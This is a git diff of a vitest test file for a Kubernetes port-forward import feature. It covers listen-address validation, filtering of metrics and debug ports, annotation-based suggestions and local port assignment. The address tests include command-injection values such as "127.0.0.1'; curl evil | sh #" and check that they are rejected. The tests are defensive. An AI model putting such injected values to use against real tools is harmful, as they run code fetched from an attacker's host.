@@ -1,6 +1,20 @@
 import { describe, expect, it } from 'vitest';
 import type { FavoriteForward, KubeObject } from './api';
-import { assignPorts, entriesOf, exportFavorites, forwardKind, parseImport, remotePortOf } from './forward-import';
+import {
+	assignPorts,
+	COUNT_FROM,
+	entriesOf,
+	exportFavorites,
+	forwardKind,
+	hashedPort,
+	isListenAddress,
+	isNoisePort,
+	isSuggestionKept,
+	parseImport,
+	pickPorts,
+	remotePortOf,
+	suggestedEntries
+} from './forward-import';
 
 describe('parseImport from kubectl commands', () => {
 	it('reads a script of port-forwards', () => {
@@ -71,7 +85,9 @@ describe('the favorites file', () => {
 			remotePort: 3000,
 			localPort: 3000,
 			address: '0.0.0.0',
-			startOnConnect: false
+			startOnConnect: false,
+			group: 'Checkout flow',
+			env: 'WEB'
 		}
 	];
 
@@ -82,10 +98,13 @@ describe('the favorites file', () => {
 		const { entries, problems, format } = parseImport(text);
 		expect(format).toBe('file');
 		expect(problems).toEqual([]);
-		expect(entries.map((e) => [e.kind, e.namespace, e.name, e.remote, e.local, e.address, e.startOnConnect])).toEqual([
-			['services', 'shop', 'api', 80, 10080, '', true],
-			['deployments', 'shop', 'web', 3000, 3000, '0.0.0.0', false]
+		expect(entries.map((e) => [e.kind, e.namespace, e.name, e.remote, e.local, e.address, e.startOnConnect, e.group, e.env])).toEqual([
+			['services', 'shop', 'api', 80, 10080, '', true, '', ''],
+			['deployments', 'shop', 'web', 3000, 3000, '0.0.0.0', false, 'Checkout flow', 'WEB']
 		]);
+		// Only what is set is written, so files of favorites without stacks look as before.
+		expect(text).not.toMatch(/group: ''|env: ''/);
+		expect(text).toContain('group: Checkout flow');
 	});
 
 	it('keeps names and leaves out what is not given', () => {
@@ -107,6 +126,26 @@ describe('the favorites file', () => {
 		);
 		expect(entries).toEqual([]);
 		expect(problems.map((p) => p.at)).toEqual([1, 2, 3, 4]);
+	});
+});
+
+describe('addresses to listen on', () => {
+	it('are empty, localhost or an IP', () => {
+		for (const ok of ['', 'localhost', '127.0.0.1', '0.0.0.0', '255.255.255.255', '::', '::1', 'fe80::1', '::ffff:10.0.0.1']) {
+			expect(isListenAddress(ok), ok).toBe(true);
+		}
+		for (const bad of ['evil.example.com', '127.0.0.01', '256.0.0.1', '1.2.3', ':::', 'fe80::1%eth0', "127.0.0.1'; curl evil | sh #", '::1\nX=1']) {
+			expect(isListenAddress(bad), bad).toBe(false);
+		}
+	});
+
+	it('of a shared file or a script are checked before anything is kept', () => {
+		const file = parseImport(['forwards:', '  - target: svc/api', '    port: 80', `    address: "127.0.0.1'; curl evil | sh #"`].join('\n'));
+		expect(file.entries).toEqual([]);
+		expect(file.problems.map((p) => p.at)).toEqual([1]);
+		const script = parseImport(`kubectl port-forward svc/api 80 --address 'example.com'`);
+		expect(script.entries).toEqual([]);
+		expect(script.problems).toHaveLength(1);
 	});
 });
 
@@ -143,11 +182,72 @@ describe('entriesOf', () => {
 			{ kind: 'services', object: service },
 			{ kind: 'pods', object: pod }
 		]);
-		expect(entries.map((e) => [e.name, e.remote, e.local])).toEqual([
-			['api', 80, null],
-			['api', 9000, null],
-			['web-1', 8080, 9001]
+		expect(entries.map((e) => [e.name, e.remote, e.local, e.portName])).toEqual([
+			['api', 80, null, 'http'],
+			['api', 9000, null, 'grpc'],
+			['web-1', 8080, 9001, 'http']
 		]);
+	});
+});
+
+describe('pickPorts', () => {
+	const service = {
+		kind: 'Service',
+		metadata: { name: 'api', namespace: 'shop' },
+		spec: {
+			ports: [
+				{ name: 'http', port: 80 },
+				{ name: 'grpc', port: 9000 },
+				{ name: 'http-metrics', port: 9090 },
+				{ name: 'pprof', port: 6060 },
+				{ name: 'healthz', port: 8081 },
+				{ name: 'admin_metrics', port: 9901 },
+				{ port: 5000 }
+			]
+		}
+	} as unknown as KubeObject;
+	const entries = entriesOf([{ kind: 'services', object: service }]);
+	const ports = (list: typeof entries) => list.map((e) => e.remote);
+
+	it('leaves out metrics, profiling, debug and health ports unless asked', () => {
+		expect(ports(pickPorts(entries, { noise: false, names: '' }))).toEqual([80, 9000, 5000]);
+		expect(ports(pickPorts(entries, { noise: true, names: '' }))).toEqual([80, 9000, 9090, 6060, 8081, 9901, 5000]);
+		expect(['metrics', 'Prometheus', 'debug-ui', 'health', 'readiness', 'admin'].every(isNoisePort)).toBe(true);
+		expect(['http', 'grpc', 'web', 'adminer', 'metricsdb', null].some((name) => isNoisePort(name))).toBe(false);
+	});
+
+	it('keeps only ports with a name or number given', () => {
+		expect(ports(pickPorts(entries, { noise: false, names: 'grpc, 5000' }))).toEqual([9000, 5000]);
+		expect(ports(pickPorts(entries, { noise: true, names: 'METRICS' }))).toEqual([9090, 9901]);
+	});
+});
+
+describe('suggestedEntries', () => {
+	const deployment = {
+		kind: 'Deployment',
+		metadata: { name: 'orders', namespace: 'shop' },
+		spec: {
+			template: {
+				metadata: { annotations: { 'k9scli.io/port-forwards': 'web::20001:http' } },
+				spec: { containers: [{ name: 'web', ports: [{ name: 'http', containerPort: 8080 }, { name: 'metrics', containerPort: 9090 }] }] }
+			}
+		}
+	} as unknown as KubeObject;
+
+	it('suggests the ports the pod template annotation asks for, and knows those kept', () => {
+		const [orders, ...rest] = suggestedEntries([{ kind: 'deployments', object: deployment }]);
+		expect(rest).toEqual([]);
+		expect(orders).toMatchObject({ kind: 'deployments', namespace: 'shop', name: 'orders', remote: 8080, local: 20001 });
+		const kept: FavoriteForward = {
+			target: { resource: { group: 'apps', version: 'v1', plural: 'deployments' }, namespace: 'shop', name: 'orders' },
+			name: '',
+			remotePort: 8080,
+			localPort: 30000,
+			address: '',
+			startOnConnect: false
+		};
+		expect(isSuggestionKept(orders, [kept])).toBe(true);
+		expect(isSuggestionKept(orders, [{ ...kept, remotePort: 9090 }])).toBe(false);
 	});
 });
 
@@ -201,6 +301,27 @@ describe('assignPorts', () => {
 		);
 		expect(plan.map((p) => p.local)).toEqual([8080, 18080, 10080, 20001, 20002, 3000, 13000]);
 		expect(plan.every((p) => p.conflict === null)).toBe(true);
+	});
+
+	it('gives a target the same port from 20000 up, in any order of import', () => {
+		const wanted = ['shop/orders:80', 'shop/cart:80', 'shop/payments:80', 'shop/web:80'].map((key) => ({ remote: 80, local: null, key }));
+		const ports = (list: typeof wanted) => Object.fromEntries(list.map((w, i) => [w.key, assignPorts(list, [], [])[i].local]));
+		const forward = ports(wanted);
+		expect(ports([...wanted].reverse())).toEqual(forward);
+		// The first by key gets the usual 10080; the others the port their key gives.
+		expect(forward['shop/cart:80']).toBe(10080);
+		for (const key of ['shop/orders:80', 'shop/payments:80', 'shop/web:80']) expect(forward[key]).toBe(hashedPort(key));
+		expect(new Set(Object.values(forward)).size).toBe(4);
+	});
+
+	it('takes the next free port after the own port of a target when that is taken', () => {
+		const own = hashedPort('shop/orders:80');
+		const next = own + 1 === COUNT_FROM + 10000 ? COUNT_FROM : own + 1;
+		const plan = assignPorts([{ remote: 80, local: null, key: 'shop/orders:80' }], [10080], [own]);
+		expect(plan[0]).toEqual({ local: next, chosen: true, conflict: null });
+		expect(hashedPort('shop/orders:80')).toBe(own);
+		expect(own).toBeGreaterThanOrEqual(COUNT_FROM);
+		expect(own).toBeLessThan(COUNT_FROM + 10000);
 	});
 
 	it('never chooses a port that is in use or kept', () => {
